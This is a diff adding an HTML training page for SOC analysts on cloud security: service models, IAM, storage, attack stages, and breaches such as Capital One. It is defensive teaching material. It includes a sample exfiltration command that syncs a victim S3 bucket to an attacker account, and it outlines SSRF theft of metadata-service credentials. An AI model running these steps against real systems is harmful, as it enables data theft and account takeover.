+        <div class="hero-stat"><span class="stat-num">20+</span><span class="stat-label">YouTube Resources</span></div>
+      </div>
+    </div>
+
+    <div class="module-body">
+      <div class="section-label">Your Job as a SOC L1</div>
+      <div class="diagram-wrap">
+        <div class="diagram-title">The 3 Questions You Must Answer When an Alert Fires</div>
+        <div style="display:grid;grid-template-columns:repeat(3,1fr);gap:12px">
+          <div style="background:rgba(56,189,248,.07);border:1px solid rgba(56,189,248,.2);border-radius:10px;padding:16px;text-align:center">
+            <div style="font-size:24px;margin-bottom:8px">🔍</div>
+            <div style="font-size:13px;font-weight:700;color:var(--accent);margin-bottom:6px">What happened?</div>
+            <div style="font-size:12px;color:var(--muted2)">Read the log. Identify the action, actor, and target resource.</div>
+          </div>
+          <div style="background:rgba(129,140,248,.07);border:1px solid rgba(129,140,248,.2);border-radius:10px;padding:16px;text-align:center">
+            <div style="font-size:24px;margin-bottom:8px">✅</div>
+            <div style="font-size:13px;font-weight:700;color:var(--accent2);margin-bottom:6px">Is it real?</div>
+            <div style="font-size:12px;color:var(--muted2)">True positive or false positive? Compare against normal behavior.</div>
+          </div>
+          <div style="background:rgba(251,146,60,.07);border:1px solid rgba(251,146,60,.2);border-radius:10px;padding:16px;text-align:center">
+            <div style="font-size:24px;margin-bottom:8px">🔥</div>
+            <div style="font-size:13px;font-weight:700;color:var(--accent4);margin-bottom:6px">How bad is it?</div>
+            <div style="font-size:12px;color:var(--muted2)">Critical / High / Medium / Low. Who needs to know?</div>
+          </div>
+        </div>
+      </div>
+
+      <div class="section-label" style="margin-top:28px">Study Priority Order</div>
+      <div class="priority-list">
+        <div class="priority-item"><span class="priority-num">1</span><div><div class="pri-title">Cloud Basics & Shared Responsibility</div><div class="pri-time">⏱ 1 week</div></div></div>
+        <div class="priority-item"><span class="priority-num">2</span><div><div class="pri-title">IAM first, then Storage, then Compute</div><div class="pri-time">⏱ 2 weeks</div></div></div>
+        <div class="priority-item"><span class="priority-num">3</span><div><div class="pri-title">Cloud Attack Techniques — Initial Access + Exfiltration</div><div class="pri-time">⏱ 2 weeks</div></div></div>
+        <div class="priority-item"><span class="priority-num">4</span><div><div class="pri-title">CloudTrail + Azure AD Logs + SIEM Ingestion Pipeline</div><div class="pri-time">⏱ 2 weeks</div></div></div>
+        <div class="priority-item"><span class="priority-num">5</span><div><div class="pri-title">IR Scenarios, Triage Process, Evidence Checklist</div><div class="pri-time">⏱ Ongoing Practice</div></div></div>
+      </div>
+
+      <div class="hands-on">
+        <h5>🖥️ Hands-on Tip</h5>
+        <p>Set up a free AWS or Azure account. Enable CloudTrail. Create a test IAM user. Make some API calls. Find them in CloudTrail logs. Forward to a free Elastic/Splunk trial. Write one detection rule. That single exercise teaches more than a week of reading.</p>
+      </div>
+    </div>
+  </section>
+
+  <!-- MODULE 1 -->
+  <section id="m1-section" class="module-section">
+    <div class="module-header">
+      <div class="module-tag tag-blue">Module 1 · Cloud Basics</div>
+      <h3>☁️ Cloud Basics for SOC Analysts</h3>
+      <p class="goal">Goal: Understand what you're defending before you defend it.</p>
+    </div>
+    <div class="module-body">
+
+      <!-- 1.1 -->
+      <div class="topic-card" id="tc-1-1">
+        <div class="topic-header" onclick="toggleTopic('tc-1-1')">
+          <div class="topic-icon" style="background:rgba(56,189,248,.1)">☁️</div>
+          <div><div class="topic-title">1.1 What is Cloud Computing?</div><div class="topic-subtitle">Why organizations moved to cloud + the 3 major providers</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <p style="font-size:13.5px;color:var(--muted2);margin-top:12px">Cloud computing means <strong>renting computing resources over the internet</strong> instead of owning physical servers. Think of it like using electricity from the grid instead of running your own generator.</p>
+          <ul class="point-list" style="margin-top:12px">
+            <li><strong>Why organizations moved to cloud:</strong> Faster deployment, no hardware costs, scale up/down on demand, pay for what you use.</li>
+            <li><strong>On-premise vs Cloud:</strong> On-prem = you own the hardware and are responsible for everything. Cloud = provider owns hardware, you rent resources.</li>
+            <li><strong>SOC difference:</strong> You can't physically walk to the server. All investigation is done through logs, APIs, and the cloud console.</li>
+          </ul>
+          <div class="section-label" style="margin-top:18px">The 3 Major Cloud Providers</div>
+          <div class="provider-grid">
+            <div class="provider-card">
+              <div class="prov-icon">🟠</div>
+              <div class="prov-name">Amazon AWS</div>
+              <div class="prov-desc">Market leader. Most enterprises use AWS. Dominant in security tooling.</div>
+              <div class="prov-services"><span class="prov-chip">EC2</span><span class="prov-chip">S3</span><span class="prov-chip">IAM</span><span class="prov-chip">GuardDuty</span></div>
+            </div>
+            <div class="provider-card">
+              <div class="prov-icon">🔵</div>
+              <div class="prov-name">Microsoft Azure</div>
+              <div class="prov-desc">Dominant in enterprises using Microsoft 365. Best Active Directory integration.</div>
+              <div class="prov-services"><span class="prov-chip">Entra ID</span><span class="prov-chip">Sentinel</span><span class="prov-chip">Blob</span><span class="prov-chip">Defender</span></div>
+            </div>
+            <div class="provider-card">
+              <div class="prov-icon">🟡</div>
+              <div class="prov-name">Google GCP</div>
+              <div class="prov-desc">Growing fast. Strong in analytics and AI workloads. Used by tech companies.</div>
+              <div class="prov-services"><span class="prov-chip">BigQuery</span><span class="prov-chip">GKE</span><span class="prov-chip">Chronicle</span></div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- 1.2 -->
+      <div class="topic-card" id="tc-1-2">
+        <div class="topic-header" onclick="toggleTopic('tc-1-2')">
+          <div class="topic-icon" style="background:rgba(129,140,248,.1)">🧱</div>
+          <div><div class="topic-title">1.2 Cloud Service Models — IaaS, PaaS, SaaS</div><div class="topic-subtitle">Your monitoring scope changes depending on the model</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <p style="font-size:13.5px;color:var(--muted2);margin-top:12px">Think of these models as a <strong>pizza analogy</strong>: how much do you make yourself vs. get delivered?</p>
+          <div class="diagram-wrap" style="margin-top:14px">
+            <div class="diagram-title">Service Models — What Your Customer Manages</div>
+            <div class="service-models">
+              <div class="svc-box svc-iaas">
+                <div class="svc-icon">🖥️</div>
+                <div class="svc-name">IaaS</div>
+                <div class="svc-desc">You manage OS, apps, data. Provider gives you raw servers.</div>
+                <div class="svc-ex">AWS EC2 · Azure VM · GCP Compute</div>
+                <div class="svc-resp" style="color:var(--accent)">SOC scope: Full stack</div>
+              </div>
+              <div class="svc-box svc-paas">
+                <div class="svc-icon">⚙️</div>
+                <div class="svc-name">PaaS</div>
+                <div class="svc-desc">You manage only your app and data. Platform is handled.</div>
+                <div class="svc-ex">Azure App Service · AWS Elastic Beanstalk</div>
+                <div class="svc-resp" style="color:var(--accent2)">SOC scope: App + data</div>
+              </div>
+              <div class="svc-box svc-saas">
+                <div class="svc-icon">📦</div>
+                <div class="svc-name">SaaS</div>
+                <div class="svc-desc">Fully managed. You just use it. All you own is data + access.</div>
+                <div class="svc-ex">Microsoft 365 · Salesforce · Gmail</div>
+                <div class="svc-resp" style="color:var(--accent3)">SOC scope: Identity + data</div>
+              </div>
+            </div>
+          </div>
+          <div class="soc-callout">
+            <strong>SOC Note:</strong> In SaaS environments, your main job is watching for identity threats (suspicious logins, MFA bypass). In IaaS, you also watch network traffic, processes, and OS-level behavior.
+          </div>
+        </div>
+      </div>
+
+      <!-- 1.3 -->
+      <div class="topic-card" id="tc-1-3">
+        <div class="topic-header" onclick="toggleTopic('tc-1-3')">
+          <div class="topic-icon" style="background:rgba(52,211,153,.1)">🤝</div>
+          <div><div class="topic-title">1.3 The Shared Responsibility Model</div><div class="topic-subtitle">The most critical concept for every SOC analyst</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <p style="font-size:13.5px;color:var(--muted2);margin-top:12px">The cloud provider and the customer <strong>share the responsibility for security</strong>. Understanding this boundary is fundamental — it tells you exactly what you're responsible for monitoring.</p>
+          <div class="diagram-wrap" style="margin-top:14px">
+            <div class="diagram-title">Shared Responsibility — IaaS Example</div>
+            <div class="resp-model">
+              <div class="resp-col provider">
+                <h5>☁️ Cloud Provider Secures</h5>
+                <div class="resp-item">Physical data centers & hardware</div>
+                <div class="resp-item">Network infrastructure</div>
+                <div class="resp-item">Hypervisor & virtualization</div>
+                <div class="resp-item">Storage hardware</div>
+                <div class="resp-item">Global network backbone</div>
+              </div>
+              <div class="resp-col customer">
+                <h5>👤 Customer Secures (YOU)</h5>
+                <div class="resp-item">Operating System & patches</div>
+                <div class="resp-item">Applications installed</div>
+                <div class="resp-item">IAM users & permissions</div>
+                <div class="resp-item">Data encryption</div>
+                <div class="resp-item">Firewall rules (Security Groups)</div>
+              </div>
+            </div>
+          </div>
+          <div class="warn-callout">
+            <strong>⚠️ Key Insight:</strong> When a public S3 bucket leaks data, that's the customer's misconfiguration — not AWS's fault. Detecting these misconfigurations in the customer's zone is YOUR job as a SOC analyst.
+          </div>
+        </div>
+      </div>
+
+      <!-- 1.4 + 1.5 -->
+      <div class="topic-card" id="tc-1-4">
+        <div class="topic-header" onclick="toggleTopic('tc-1-4')">
+          <div class="topic-icon" style="background:rgba(251,146,60,.1)">🌍</div>
+          <div><div class="topic-title">1.4–1.5 Deployment Models & Key Concepts</div><div class="topic-subtitle">Public, Private, Hybrid + essential cloud vocabulary</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <ul class="point-list" style="margin-top:12px">
+            <li><strong>Public Cloud:</strong> Resources shared across many customers but logically isolated. AWS, Azure, GCP.</li>
+            <li><strong>Private Cloud:</strong> Dedicated to one organization. More control, higher cost.</li>
+            <li><span class="warn">Hybrid Cloud:</span> Mix of on-prem + public cloud. Common in enterprises. Creates <span class="warn">blind spots</span> — attacker can pivot between environments.</li>
+            <li><strong>Multi-cloud:</strong> Using AWS + Azure + GCP simultaneously. Complexity = more attack surface.</li>
+          </ul>
+          <div class="section-label" style="margin-top:18px">Key Vocabulary Every SOC Analyst Must Know</div>
+          <div class="iam-grid">
+            <div class="iam-box"><div class="iam-icon">🗺️</div><div class="iam-name">Region / AZ</div><div class="iam-desc">Geographic location of cloud resources. "us-east-1", "eu-west-2". Unusual region = red flag.</div></div>
+            <div class="iam-box"><div class="iam-icon">🏢</div><div class="iam-name">Tenant</div><div class="iam-desc">Your organization's isolated cloud environment. A breach may cross tenants.</div></div>
+            <div class="iam-box"><div class="iam-icon">🗄️</div><div class="iam-name">Bucket / Blob</div><div class="iam-desc">Object storage (S3, Azure Blob). Frequent attack target — especially if made public.</div></div>
+            <div class="iam-box"><div class="iam-icon">⚡</div><div class="iam-name">Serverless</div><div class="iam-desc">Lambda / Azure Functions. No server to monitor — only logs. Can be abused for exfiltration.</div></div>
+          </div>
+        </div>
+      </div>
+
+      <!-- YouTube M1 -->
+      <div class="yt-section">
+        <div class="yt-header">
+          <div class="yt-icon">▶</div>
+          <h4>Recommended YouTube Videos — Module 1</h4>
+        </div>
+        <div class="yt-grid">
+          <a class="yt-card" href="https://www.youtube.com/watch?v=mxT233EdY5c" target="_blank">
+            <div class="yt-thumb">▶</div>
+            <div><div class="yt-title">Cloud Computing in 100 Seconds</div><div class="yt-channel">Fireship</div></div>
+          </a>
+          <a class="yt-card" href="https://www.youtube.com/watch?v=M988_fsOSWo" target="_blank">
+            <div class="yt-thumb">▶</div>
+            <div><div class="yt-title">IaaS vs PaaS vs SaaS Explained</div><div class="yt-channel">IBM Technology</div></div>
+          </a>
+          <a class="yt-card" href="https://www.youtube.com/watch?v=CAm0cBMb0OE" target="_blank">
+            <div class="yt-thumb">▶</div>
+            <div><div class="yt-title">AWS Shared Responsibility Model</div><div class="yt-channel">AWS Official</div></div>
+          </a>
+          <a class="yt-card" href="https://www.youtube.com/watch?v=0RHbHkRFkXM" target="_blank">
+            <div class="yt-thumb">▶</div>
+            <div><div class="yt-title">Cloud Computing Basics for Beginners</div><div class="yt-channel">TechWorld with Nana</div></div>
+          </a>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- MODULE 2 -->
+  <section id="m2-section" class="module-section">
+    <div class="module-header">
+      <div class="module-tag tag-purple">Module 2 · Core Services</div>
+      <h3>🔑 Core Cloud Services — Attack Surface Awareness</h3>
+      <p class="goal">Goal: Know what services exist so you know what attackers target.</p>
+    </div>
+    <div class="module-body">
+
+      <!-- 2.1 IAM -->
+      <div class="topic-card" id="tc-2-1">
+        <div class="topic-header" onclick="toggleTopic('tc-2-1')">
+          <div class="topic-icon" style="background:rgba(248,113,113,.1)">👑</div>
+          <div><div class="topic-title">2.1 Identity & Access Management (IAM) — The Crown Jewel</div><div class="topic-subtitle">#1 attack vector in cloud — understand this deeply</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <p style="font-size:13.5px;color:var(--muted2);margin-top:12px">IAM controls <strong>WHO can do WHAT in a cloud environment</strong>. If an attacker compromises IAM, they can control everything. This is your most important area to monitor.</p>
+          <div class="diagram-wrap" style="margin-top:14px">
+            <div class="diagram-title">IAM Building Blocks</div>
+            <div class="iam-grid">
+              <div class="iam-box"><div class="iam-icon">👤</div><div class="iam-name">User</div><div class="iam-desc">A person with login credentials. Has access keys for CLI/API use.</div></div>
+              <div class="iam-box"><div class="iam-icon">👥</div><div class="iam-name">Group</div><div class="iam-desc">Collection of users. Assign policies to groups instead of individuals.</div></div>
+              <div class="iam-box"><div class="iam-icon">🎭</div><div class="iam-name">Role</div><div class="iam-desc">Assumed by services or users temporarily. Can be chained for privilege escalation.</div></div>
+              <div class="iam-box"><div class="iam-icon">📜</div><div class="iam-name">Policy</div><div class="iam-desc">JSON document defining permissions. "Allow s3:GetObject on *" = dangerous.</div></div>
+            </div>
+          </div>
+          <ul class="point-list" style="margin-top:14px">
+            <li><strong>Service Accounts / Service Principals:</strong> Machine identities. Attackers love compromising these — they have no MFA and often have broad permissions.</li>
+            <li><span class="danger">No MFA on an IAM user</span> = massive red flag. Always escalate alerts involving MFA-less admin users.</li>
+            <li><span class="danger">Over-permissive roles</span> = "Admin" access granted to everything. Principle of least privilege violated.</li>
+          </ul>
+          <div class="danger-callout">
+            <strong>🔴 SOC Priority:</strong> IAM abuse is the #1 attack vector in cloud. Every SOC alert involving identity — new users, new roles, policy changes — must be investigated immediately.
+          </div>
+        </div>
+      </div>
+
+      <!-- 2.2 Compute -->
+      <div class="topic-card" id="tc-2-2">
+        <div class="topic-header" onclick="toggleTopic('tc-2-2')">
+          <div class="topic-icon" style="background:rgba(56,189,248,.1)">💻</div>
+          <div><div class="topic-title">2.2 Compute Services</div><div class="topic-subtitle">VMs, Containers, and Serverless — what attackers do with them</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <ul class="point-list" style="margin-top:12px">
+            <li><strong>Virtual Machines (EC2/Azure VM/GCP Compute):</strong> Attackers use compromised VMs for cryptomining, lateral movement, or Command &amp; Control (C2) hosting.</li>
+            <li><strong>Containers (Docker + Kubernetes):</strong> Each container is an isolated process. Escaped containers can compromise the host OS. Kubernetes API = major attack target.</li>
+            <li><strong>Serverless (Lambda/Azure Functions):</strong> No server to monitor — only logs exist. Can be abused to exfiltrate data in small chunks. Unusual execution count = alert.</li>
+          </ul>
+          <div class="soc-callout">
+            <strong>SOC Tip:</strong> Watch for EC2 instances connecting to known cryptocurrency mining pool IPs (e.g., xmrpool.eu, pool.minexmr.com). GuardDuty flags these automatically as CryptoCurrency findings.
+          </div>
+        </div>
+      </div>
+
+      <!-- 2.3 Storage -->
+      <div class="topic-card" id="tc-2-3">
+        <div class="topic-header" onclick="toggleTopic('tc-2-3')">
+          <div class="topic-icon" style="background:rgba(251,146,60,.1)">🗄️</div>
+          <div><div class="topic-title">2.3 Storage Services</div><div class="topic-subtitle">S3 / Azure Blob — top target for data exfiltration</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <ul class="point-list" style="margin-top:12px">
+            <li><strong>Object Storage:</strong> S3 (AWS), Azure Blob Storage, GCP Cloud Storage. Used for files, backups, database dumps, app configs, and logs.</li>
+            <li><span class="danger">Public vs Private bucket:</span> A single misconfiguration making a bucket public = instant data breach. No authentication required to download files.</li>
+            <li><strong>What's in buckets?</strong> Customer PII, financial records, source code, employee data, SSL certificates, hardcoded secrets.</li>
+          </ul>
+          <div class="warn-callout">
+            <strong>⚠️ Alert Pattern:</strong> Thousands of S3 GetObject calls from an unknown external IP in a short timeframe = active data exfiltration. Check the bytes transferred immediately.
+          </div>
+        </div>
+      </div>
+
+      <!-- 2.4 Networking + 2.5 + 2.6 -->
+      <div class="topic-card" id="tc-2-4">
+        <div class="topic-header" onclick="toggleTopic('tc-2-4')">
+          <div class="topic-icon" style="background:rgba(52,211,153,.1)">🌐</div>
+          <div><div class="topic-title">2.4–2.6 Networking, Databases & Identity Providers</div><div class="topic-subtitle">VPC, Security Groups, SSO, and Azure AD</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <div class="section-label" style="margin-top:8px">Networking</div>
+          <ul class="point-list">
+            <li><strong>VPC (Virtual Private Cloud):</strong> Isolated network in the cloud. Your cloud resources live inside a VPC.</li>
+            <li><strong>Security Groups:</strong> Virtual firewall rules. A rule opening port 0.0.0.0/0 (all IPs) on SSH/RDP is a critical alert.</li>
+            <li><span class="warn">Public subnet:</span> Internet-accessible. Private subnet: no direct internet access. Databases should NEVER be in a public subnet.</li>
+          </ul>
+          <div class="section-label">Databases</div>
+          <ul class="point-list">
+            <li><strong>Common attacks:</strong> SQL injection, unauthorized API access, stealing database snapshots and sharing to attacker-owned accounts.</li>
+            <li><span class="danger">Publicly exposed databases</span> = one of the most common and catastrophic cloud misconfigurations.</li>
+          </ul>
+          <div class="section-label">Identity Providers</div>
+          <ul class="point-list">
+            <li><strong>Azure AD / Entra ID:</strong> Microsoft's cloud identity platform. Manages all user identities in Office 365 and Azure.</li>
+            <li><strong>SSO (Single Sign-On):</strong> One login for many apps. If SSO is compromised, attacker gets access to every app connected to it.</li>
+          </ul>
+          <div class="danger-callout">
+            <strong>🔴 Critical:</strong> Compromised identity provider = compromised everything connected to it.
+          </div>
+        </div>
+      </div>
+
+      <div class="yt-section">
+        <div class="yt-header"><div class="yt-icon">▶</div><h4>Recommended YouTube Videos — Module 2</h4></div>
+        <div class="yt-grid">
+          <a class="yt-card" href="https://www.youtube.com/watch?v=SXQfSHqxl4s" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">AWS IAM Tutorial for Beginners</div><div class="yt-channel">TechWorld with Nana</div></div>
+          </a>
+          <a class="yt-card" href="https://www.youtube.com/watch?v=Atg-IuV3e6A" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">AWS S3 Tutorial — Buckets Explained</div><div class="yt-channel">AWS Official</div></div>
+          </a>
+          <a class="yt-card" href="https://www.youtube.com/watch?v=7_NNlnH7sAg" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">Azure Active Directory Explained</div><div class="yt-channel">John Savill's Tech</div></div>
+          </a>
+          <a class="yt-card" href="https://www.youtube.com/watch?v=bGDK9Pq6Fk0" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">AWS VPC & Security Groups for Beginners</div><div class="yt-channel">Be a Better Dev</div></div>
+          </a>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- MODULE 3 -->
+  <section id="m3-section" class="module-section">
+    <div class="module-header">
+      <div class="module-tag tag-orange">Module 3 · Attack Techniques</div>
+      <h3>⚔️ Cloud Attack Techniques</h3>
+      <p class="goal">Goal: Know how attackers think and operate in cloud environments.</p>
+    </div>
+    <div class="module-body">
+
+      <!-- Attack lifecycle interactive -->
+      <div class="topic-card open" id="tc-3-1">
+        <div class="topic-header" onclick="toggleTopic('tc-3-1')">
+          <div class="topic-icon" style="background:rgba(251,146,60,.1)">🔄</div>
+          <div><div class="topic-title">3.1 The Cloud Attack Lifecycle</div><div class="topic-subtitle">Click each stage to see what attackers do — and what you should detect</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <div class="diagram-wrap" style="margin-top:10px">
+            <div class="diagram-title">MITRE ATT&CK for Cloud — Attack Stages (Click to Explore)</div>
+            <div class="attack-flow">
+              <div class="attack-step active" onclick="showAttackStep(this, 'Initial Access: Phishing, stolen API keys, misconfigured services, exposed management ports. Attacker gets their first foothold.')">
+                <div class="step-icon">🚪</div><div class="step-name">Initial Access</div><div class="step-num">01</div>
+              </div>
+              <div class="attack-arrow">→</div>
+              <div class="attack-step" onclick="showAttackStep(this, 'Execution: Running malicious code on a compromised VM, Lambda function, or container. Establishing command and control.')">
+                <div class="step-icon">⚙️</div><div class="step-name">Execution</div><div class="step-num">02</div>
+              </div>
+              <div class="attack-arrow">→</div>
+              <div class="attack-step" onclick="showAttackStep(this, 'Persistence: Creating backdoor IAM users, new access keys, modifying trust policies. Goal: survive password resets and reboots.')">
+                <div class="step-icon">🔒</div><div class="step-name">Persistence</div><div class="step-num">03</div>
+              </div>
+              <div class="attack-arrow">→</div>
+              <div class="attack-step" onclick="showAttackStep(this, 'Privilege Escalation: Moving from limited to admin access. Role chaining, iam:PassRole abuse, metadata service SSRF attacks.')">
+                <div class="step-icon">⬆️</div><div class="step-name">Priv Escalation</div><div class="step-num">04</div>
+              </div>
+              <div class="attack-arrow">→</div>
+              <div class="attack-step" onclick="showAttackStep(this, 'Lateral Movement: Pivoting between cloud accounts, services, or from cloud to on-premise. Cross-account role abuse.')">
+                <div class="step-icon">↔️</div><div class="step-name">Lateral Move</div><div class="step-num">05</div>
+              </div>
+              <div class="attack-arrow">→</div>
+              <div class="attack-step" onclick="showAttackStep(this, 'Exfiltration: Copying S3 buckets to attacker accounts, sharing database snapshots, DNS tunneling. Large data transfers = critical alert.')">
+                <div class="step-icon">📤</div><div class="step-name">Exfiltration</div><div class="step-num">06</div>
+              </div>
+              <div class="attack-arrow">→</div>
+              <div class="attack-step" onclick="showAttackStep(this, 'Impact: Ransomware encrypting S3 buckets, cryptomining on victim compute, destroying logs, deleting cloud resources.')">
+                <div class="step-icon">💥</div><div class="step-name">Impact</div><div class="step-num">07</div>
+              </div>
+            </div>
+            <div class="attack-detail" id="attackDetail">
+              <strong style="color:var(--accent)">Initial Access:</strong> Phishing, stolen API keys, misconfigured services, exposed management ports. Attacker gets their first foothold.
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- 3.2 Initial Access -->
+      <div class="topic-card" id="tc-3-2">
+        <div class="topic-header" onclick="toggleTopic('tc-3-2')">
+          <div class="topic-icon" style="background:rgba(248,113,113,.1)">🚪</div>
+          <div><div class="topic-title">3.2 Initial Access — How Attackers Get In</div><div class="topic-subtitle">The most common entry points you'll see in cloud alerts</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <ul class="point-list" style="margin-top:12px">
+            <li><strong>Phishing for cloud credentials:</strong> Fake login pages harvest AWS/Azure/GCP console passwords. Check for logins from new countries immediately after.</li>
+            <li><strong>Credential stuffing:</strong> Automated login attempts using leaked password databases. Watch for bulk failed logins followed by one success.</li>
+            <li><span class="danger">Exposed API keys in GitHub:</span> Developer accidentally commits AWS secret keys. Bots scan GitHub 24/7 for these. Average time to abuse: under 2 minutes.</li>
+            <li><strong>Misconfigured services:</strong> Public S3 buckets, RDP (3389) or SSH (22) exposed to 0.0.0.0/0. Scanners find these within hours.</li>
+            <li><strong>OAuth app abuse:</strong> Attacker tricks user to approve malicious app that gets persistent access without needing password.</li>
+            <li><strong>Stolen session tokens:</strong> Captured browser cookies bypass MFA entirely. Token is valid until it expires.</li>
+          </ul>
+        </div>
+      </div>
+
+      <!-- 3.3 Persistence + 3.4 PrivEsc -->
+      <div class="topic-card" id="tc-3-3">
+        <div class="topic-header" onclick="toggleTopic('tc-3-3')">
+          <div class="topic-icon" style="background:rgba(251,191,36,.1)">🔒</div>
+          <div><div class="topic-title">3.3–3.4 Persistence & Privilege Escalation</div><div class="topic-subtitle">How attackers stay in and gain more power</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <div class="section-label" style="margin-top:8px">Persistence Techniques</div>
+          <ul class="point-list">
+            <li><strong>Backdoor IAM users:</strong> Attacker creates new admin IAM user at 2AM. Common and easy to detect — watch CloudTrail for CreateUser events at odd hours.</li>
+            <li><strong>New access keys:</strong> Attacker generates access keys on an existing user's account. Old keys deleted, new ones activated.</li>
+            <li><strong>Modifying trust policies:</strong> Adding external AWS account to a role's trust policy. Allows attacker to assume roles from their own account.</li>
+          </ul>
+          <div class="section-label">Privilege Escalation Techniques</div>
+          <ul class="point-list">
+            <li><strong>Role chaining:</strong> User assumes Role A → Role A can assume Role B (admin) → attacker escalates to admin without directly having it.</li>
+            <li><span class="danger">SSRF → IMDS attack:</span> Server-Side Request Forgery to hit http://169.254.169.254 (metadata service) → steal EC2 instance IAM credentials. Classic cloud attack.</li>
+            <li><strong>iam:PassRole abuse:</strong> User can pass a privileged role to a Lambda → Lambda executes with admin permissions → escalation achieved.</li>
+          </ul>
+          <div class="warn-callout">
+            <strong>🚨 SOC Red Flag:</strong> A low-privilege user suddenly calling admin-level API actions (e.g., CreateRole, AttachRolePolicy) = active privilege escalation attempt.
+          </div>
+        </div>
+      </div>
+
+      <!-- 3.5 + 3.6 Lateral + Exfil -->
+      <div class="topic-card" id="tc-3-4">
+        <div class="topic-header" onclick="toggleTopic('tc-3-4')">
+          <div class="topic-icon" style="background:rgba(129,140,248,.1)">📤</div>
+          <div><div class="topic-title">3.5–3.6 Lateral Movement & Data Exfiltration</div><div class="topic-subtitle">Spreading through cloud + stealing the crown jewels</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <div class="section-label" style="margin-top:8px">Lateral Movement</div>
+          <ul class="point-list">
+            <li><strong>Cross-account pivoting:</strong> Compromised account A has trust relationship with account B → attacker assumes roles in account B.</li>
+            <li><strong>Compromised service accounts:</strong> Service account for App A also has access to Database B. Compromise App A = access to Database B.</li>
+            <li><span class="warn">Cloud to on-prem:</span> Cloud VM with VPN access to datacenter = attacker can reach corporate network from cloud.</li>
+          </ul>
+          <div class="section-label">Data Exfiltration Methods</div>
+          <ul class="point-list">
+            <li><strong>S3 bucket copy:</strong> aws s3 sync s3://victim-bucket s3://attacker-account-bucket. Very fast. Watch for cross-account S3 actions.</li>
+            <li><strong>Database snapshot sharing:</strong> RDS snapshot shared with external AWS account ID. Attacker restores it in their own account.</li>
+            <li><strong>DNS tunneling:</strong> Data encoded in DNS queries. Hard to detect, low volume. Look for unusual DNS query patterns.</li>
+          </ul>
+        </div>
+      </div>
+
+      <!-- 3.8 Real-world breaches -->
+      <div class="topic-card" id="tc-3-5">
+        <div class="topic-header" onclick="toggleTopic('tc-3-5')">
+          <div class="topic-icon" style="background:rgba(248,113,113,.1)">📰</div>
+          <div><div class="topic-title">3.8 Real-World Cloud Breaches — Learn From History</div><div class="topic-subtitle">Capital One, Tesla, SolarWinds, Lapsus$</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <div class="log-grid" style="margin-top:10px">
+            <div class="log-card">
+              <div class="log-card-header">
+                <div class="log-dot" style="background:#ef4444"></div>
+                <div class="log-name">Capital One Breach (2019)</div>
+                <div class="log-badge badge-critical">CRITICAL</div>
+              </div>
+              <div class="log-card-desc">SSRF vulnerability in web app → attacker hit the EC2 metadata service (169.254.169.254) → stole IAM role credentials → accessed 100+ S3 buckets → 106 million records leaked.</div>
+              <div class="log-card-use">Lesson: Block IMDSv1, enforce IMDSv2, monitor unusual S3 access patterns.</div>
+            </div>
+            <div class="log-card">
+              <div class="log-card-header">
+                <div class="log-dot" style="background:#f59e0b"></div>
+                <div class="log-name">Tesla Cryptojacking (2018)</div>
+                <div class="log-badge badge-high">HIGH</div>
+              </div>
+              <div class="log-card-desc">Exposed Kubernetes dashboard with no authentication → attackers deployed cryptomining containers → used Tesla's compute for Monero mining. No data stolen.</div>
+              <div class="log-card-use">Lesson: Never expose management dashboards publicly. Watch for unusual compute costs.</div>
+            </div>
+            <div class="log-card">
+              <div class="log-card-header">
+                <div class="log-dot" style="background:#8b5cf6"></div>
+                <div class="log-name">SolarWinds Supply Chain (2020)</div>
+                <div class="log-badge badge-critical">CRITICAL</div>
+              </div>
+              <div class="log-card-desc">Compromised build pipeline injected malware into legitimate software updates. Cloud-hosted update servers distributed backdoor to 18,000+ organizations including US government.</div>
+              <div class="log-card-use">Lesson: Monitor CI/CD pipelines. Verify software supply chain integrity.</div>
+            </div>
+            <div class="log-card">
+              <div class="log-card-header">
+                <div class="log-dot" style="background:#06b6d4"></div>
+                <div class="log-name">Lapsus$ Group Attacks (2022)</div>
+                <div class="log-badge badge-high">HIGH</div>
+              </div>
+              <div class="log-card-desc">Social engineering + SIM swapping + MFA fatigue attacks → stole cloud credentials from Microsoft, Okta, NVIDIA, Samsung. No sophisticated malware — just identity abuse.</div>
+              <div class="log-card-use">Lesson: Enforce phishing-resistant MFA (FIDO2). Watch for MFA push fatigue patterns.</div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <div class="yt-section">
+        <div class="yt-header"><div class="yt-icon">▶</div><h4>Recommended YouTube Videos — Module 3</h4></div>
+        <div class="yt-grid">
+          <a class="yt-card" href="https://www.youtube.com/watch?v=8_K0SBqQKic" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">MITRE ATT&CK for Cloud Explained</div><div class="yt-channel">Cloud Security Podcast</div></div>
+          </a>
+          <a class="yt-card" href="https://www.youtube.com/watch?v=7SFpNSyqVv8" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">AWS IAM Privilege Escalation Techniques</div><div class="yt-channel">HackerSploit</div></div>
+          </a>
